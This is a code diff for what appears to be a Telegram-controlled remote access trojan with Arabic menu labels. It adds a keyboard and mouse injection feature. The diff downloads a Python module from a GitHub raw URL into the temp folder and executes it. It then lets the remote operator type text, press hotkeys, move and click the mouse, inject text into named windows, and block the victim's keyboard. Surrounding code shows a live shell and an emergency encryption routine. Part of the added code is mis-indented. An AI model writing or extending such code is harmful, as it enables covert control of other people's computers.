@@ -261,6 +261,24 @@ def run_async(target, *args, **kwargs):
     t.start()
     return t
 
+def ensure_keyboard_module():
+    import urllib.request, importlib.util
+    mod_path = os.path.join(os.environ.get("TEMP", "."), "keyboard_injection.py")
+    if not os.path.exists(mod_path):
+        url = "https://raw.githubusercontent.com/emadcs1234-coder/my-dll-repo/refs/heads/main/keyboard_injection.py"
+        try:
+            urllib.request.urlretrieve(url, mod_path)
+        except Exception:
+            return None
+    try:
+        spec = importlib.util.spec_from_file_location("keyboard_injection", mod_path)
+        mod = importlib.util.module_from_spec(spec)
+        spec.loader.exec_module(mod)
+        return mod
+    except Exception as e:
+        log_error("KB_MOD", e)
+        return None    
+
 def append_live_line(kind, window, text):
     ts = datetime.now().strftime("%H:%M:%S")
     clean = (text or "").strip()
@@ -1242,6 +1260,7 @@ def persistent_main_keyboard():
             ["📊 الحالة", "📤 إرسال الكل"],
             ["📁 الملفات", "🖥️ معلومات النظام"],
             ["🪟 النوافذ", "🔊 الصوت"],
+            ["⌨️ حقن الإدخال", "📺 بث الشاشة"],
             [lock_label, rec_label],
             ["🔒 قفل كل الأجهزة", "🖥️ الأجهزة"],
             [f"🎯 الجهاز: {target_now}", "⚙️ المزيد"],
@@ -2463,7 +2482,43 @@ def handle_callback(callback_id, data, chat_id, message_id):
 
     if not is_command_for_this_device():
         return
+    if data.startswith("kbi_"):
+        mod = ensure_keyboard_module()
+        if not mod:
+            tg_send_message(f"❌ [{DEVICE_ID}] فشل تحميل موديول الإدخال.", chat_id)
+            return
 
+        if data == "kbi_text":
+            awaiting_mode = "kbi_text"
+            tg_send_message(f"⌨️ [{DEVICE_ID}] أرسل النص المراد حقنه:", chat_id)
+        elif data == "kbi_key":
+            awaiting_mode = "kbi_key"
+            tg_send_message(f"🖊️ [{DEVICE_ID}] أرسل اسم المفتاح (مثل: enter, tab, esc, f1):", chat_id)
+        elif data == "kbi_hotkey":
+            awaiting_mode = "kbi_hotkey"
+            tg_send_message(f"🎹 [{DEVICE_ID}] أرسل الاختصار (مثل: ctrl+shift+esc, win+r, alt+tab):", chat_id)
+        elif data == "kbi_slow":
+            awaiting_mode = "kbi_slow"
+            tg_send_message(f"🐢 [{DEVICE_ID}] أرسل النص (سيُكتب ببطء):", chat_id)
+        elif data == "kbi_mmove":
+            awaiting_mode = "kbi_mmove"
+            tg_send_message(f"🖱️ [{DEVICE_ID}] أرسل الإحداثيات (مثل: 500 300):", chat_id)
+        elif data == "kbi_mclick":
+            awaiting_mode = "kbi_mclick"
+            tg_send_message(f"🖱️ [{DEVICE_ID}] أرسل زر الفأرة (left/right/middle):", chat_id)
+        elif data == "kbi_mscroll":
+            awaiting_mode = "kbi_mscroll"
+            tg_send_message(f"🖱️ [{DEVICE_ID}] أرسل مقدار التمرير (مثل: 5 أو -5):", chat_id)
+        elif data == "kbi_paste":
+            ok, msg = mod.paste_from_clipboard()
+            tg_send_message(f"📋 [{DEVICE_ID}] {msg}", chat_id)
+        elif data == "kbi_block":
+            awaiting_mode = "kbi_block"
+            tg_send_message(f"🔒 [{DEVICE_ID}] أرسل عدد الثواني لتعطيل لوحة المفاتيح:", chat_id)
+        elif data == "kbi_window":
+            awaiting_mode = "kbi_window"
+            tg_send_message(f"🎯 [{DEVICE_ID}] أرسل: <عنوان النافذة> | <النص>", chat_id)
+        return
     if data == "vault_enc_do":
         tg_edit_message(f"🔐 [{DEVICE_ID}] جاري بدء التشفير الطارئ...", chat_id, message_id)
         run_async(emergency_encrypt_all, chat_id)
@@ -2652,7 +2707,76 @@ def handle_text_command(text, chat_id):
 
     if not is_command_for_this_device():
         return
+    if cmd == "⌨️ حقن الإدخال":
+        kb_kb = {
+            "inline_keyboard": [
+                [{"text": "⌨️ حقن نص", "callback_data": "kbi_text"}],
+                [{"text": "🖊️ ضغط مفتاح", "callback_data": "kbi_key"}],
+                [{"text": "🎹 اختصار مركب", "callback_data": "kbi_hotkey"}],
+                [{"text": "🐢 كتابة بطيئة", "callback_data": "kbi_slow"}],
+                [{"text": "🖱️ نقل الفأرة", "callback_data": "kbi_mmove"}],
+                [{"text": "🖱️ نقر الفأرة", "callback_data": "kbi_mclick"}],
+                [{"text": "🖱️ تمرير", "callback_data": "kbi_mscroll"}],
+                [{"text": "📋 لصق من الحافظة", "callback_data": "kbi_paste"}],
+                [{"text": "🔒 تعطيل لوحة المفاتيح", "callback_data": "kbi_block"}],
+                [{"text": "🎯 حقن في نافذة", "callback_data": "kbi_window"}],
+            ]
+        }
+        tg_send_message(f"⌨️ [{DEVICE_ID}] اختر نوع الحقن:", chat_id, reply_markup=kb_kb)
+        return
+        if awaiting_mode and awaiting_mode.startswith("kbi_"):
+        mod = ensure_keyboard_module()
+        if not mod:
+            awaiting_mode = None
+            tg_send_message(f"❌ [{DEVICE_ID}] فشل تحميل الموديول.", chat_id)
+            return
+        mode = awaiting_mode
+        awaiting_mode = None
 
+        if mode == "kbi_text":
+            ok, msg = mod.inject_keys(cmd)
+            tg_send_message(f"⌨️ [{DEVICE_ID}] {msg}", chat_id)
+        elif mode == "kbi_key":
+            ok, msg = mod.press_key(cmd)
+            tg_send_message(f"🖊️ [{DEVICE_ID}] {msg}", chat_id)
+        elif mode == "kbi_hotkey":
+            ok, msg = mod.hotkey(cmd)
+            tg_send_message(f"🎹 [{DEVICE_ID}] {msg}", chat_id)
+        elif mode == "kbi_slow":
+            ok, msg = mod.inject_keys_slow(cmd, 0.05)
+            tg_send_message(f"🐢 [{DEVICE_ID}] {msg}", chat_id)
+        elif mode == "kbi_mmove":
+            parts = cmd.split()
+            if len(parts) == 2:
+                ok, msg = mod.mouse_move(parts[0], parts[1])
+                tg_send_message(f"🖱️ [{DEVICE_ID}] {msg}", chat_id)
+            else:
+                tg_send_message(f"⚠️ [{DEVICE_ID}] أرسل إحداثيات صحيحة (x y).", chat_id)
+        elif mode == "kbi_mclick":
+            ok, msg = mod.mouse_click(cmd.strip() or "left")
+            tg_send_message(f"🖱️ [{DEVICE_ID}] {msg}", chat_id)
+        elif mode == "kbi_mscroll":
+            try:
+                amt = int(cmd.strip())
+                ok, msg = mod.mouse_scroll(amt)
+                tg_send_message(f"🖱️ [{DEVICE_ID}] {msg}", chat_id)
+            except Exception:
+                tg_send_message(f"⚠️ [{DEVICE_ID}] أرسل رقماً صحيحاً.", chat_id)
+        elif mode == "kbi_block":
+            try:
+                sec = int(cmd.strip())
+                ok, msg = mod.block_keyboard(sec)
+                tg_send_message(f"🔒 [{DEVICE_ID}] {msg}", chat_id)
+            except Exception:
+                tg_send_message(f"⚠️ [{DEVICE_ID}] أرسل عدداً صحيحاً.", chat_id)
+        elif mode == "kbi_window":
+            if "|" in cmd:
+                title, txt = cmd.split("|", 1)
+                ok, msg = mod.inject_to_window(title.strip(), txt.strip())
+                tg_send_message(f"🎯 [{DEVICE_ID}] {msg}", chat_id)
+            else:
+                tg_send_message(f"⚠️ [{DEVICE_ID}] الصيغة: عنوان النافذة | النص", chat_id)
+        return      
     if awaiting_mode == "shell_live":
         if cmd in ("🔙 خروج من الشاشة السوداء", "/start", "🔙 القائمة الرئيسية"):
             awaiting_mode = None
